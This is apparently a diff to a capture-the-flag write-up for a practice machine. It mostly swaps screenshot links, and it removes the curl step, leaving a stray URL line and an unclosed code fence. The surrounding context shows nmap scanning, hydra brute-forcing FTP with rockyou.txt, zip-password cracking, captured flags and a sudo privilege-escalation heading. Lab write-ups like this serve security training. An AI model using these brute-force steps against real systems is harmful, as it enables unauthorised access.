@@ -1,4 +1,4 @@
-![](images/11.png)
+![](images/12.png)
 
 ## **1. Introduction**
 
@@ -41,7 +41,7 @@ First, I performed an Nmap scan to identify open ports and running services.
 ```
 nmap -A -sC -sV -T4 10.49.188.134
 ```
-![](images/Screenshot%20From%202026-12-02%2010-46-25.png)
+![](images/13.png)
 **Results:**
 
 |Port|Service|Version|
@@ -84,38 +84,15 @@ server-status   (Status: 403)
 
 No interesting directories were discovered.
 
-I then used curl to inspect the website.
 
 ```
-curl -A "C" -L http://10.49.188.134
+ http://10.49.188.134
 ```
-![](images/Screenshot%20From%202026-12-02%2010-47-08.png)
+![](images/11.png)
 
-**Website response:**
 
-```
-Attention chris,
-
-Do you still remember our deal?
-Please tell agent J about the stuff ASAP.
-Also, change your god damn password, is weak!
-
-From,
-Agent R
 ```
 
-### **Important findings**
-
-The message revealed some useful information:
-
-- A user named `chris`.
-    
-- Another agent named `J`.
-    
-- Chris has a weak password.
-    
-
-This suggested that FTP might be a good starting point.
 
 ## **4. FTP Brute Force – Hydra**
 
@@ -126,7 +103,7 @@ Since FTP was open and the website mentioned Chris's weak password, I attempted 
 ```
 hydra -l chris -P /usr/share/wordlists/rockyou.txt ftp://10.49.188.134
 ```
-![](images/Screenshot%20From%202026-12-02%2010-47-29.png)
+![](images/15.png)
 
 Password discovered
 
@@ -143,7 +120,7 @@ I successfully discovered Chris's FTP credentials.
 ```
 ftp 10.49.188.134
 ```
-![](images/Screenshot%20From%202026-12-02%2010-47-41.png)
+![](images/16.png)
 
 Credentials:
 
@@ -183,7 +160,7 @@ I started by analyzing `cutie.png` using Binwalk.
 ```
 binwalk -e cutie.png
 ```
-![](images/Screenshot%20From%202026-12-02%2010-48-21.png)
+![](images/17.png)
 
 **Output:**
 
@@ -223,7 +200,7 @@ Password cracked
 ```
 alien (8702.zip/To_agentR.txt)
 ```
-![](images/Screenshot%20From%202026-12-02%2010-48-36.png)
+![](images/18.png)
 
 The ZIP password was:
 
@@ -271,7 +248,7 @@ By,
 Agent R
 ```
 `
-![](images/Screenshot%20From%202026-12-02%2010-49-21.png)
+![](images/19.png)
 
 ### **Base64 Decoding**
 
@@ -327,7 +304,7 @@ ask agent R who set this password for you.
 Your buddy,
 chris
 ```
-![](images/Screenshot%20From%202026-12-02%2010-50-10.png)
+![](images/110.png)
 
 ### **Credentials discovered**
 
@@ -390,7 +367,7 @@ User flag captured
 ```
 b03d975e8c92a7c04146cfa7a5a313c7
 ```
-![](images/Screenshot%20From%202026-12-02%2010-50-25.png)
+![](images/111.png)
 
 ## **8. Privilege Escalation – Sudo Misconfiguration**
 
@@ -480,7 +457,7 @@ cat /root/root.txt
 ```
 b53a02f55b57d4439e3341834d70c062
 ```
-![](images/Screenshot%20From%202026-12-02%2010-50-41.png)
+![](images/112.png)
 
 Machine completed – Root obtained
 
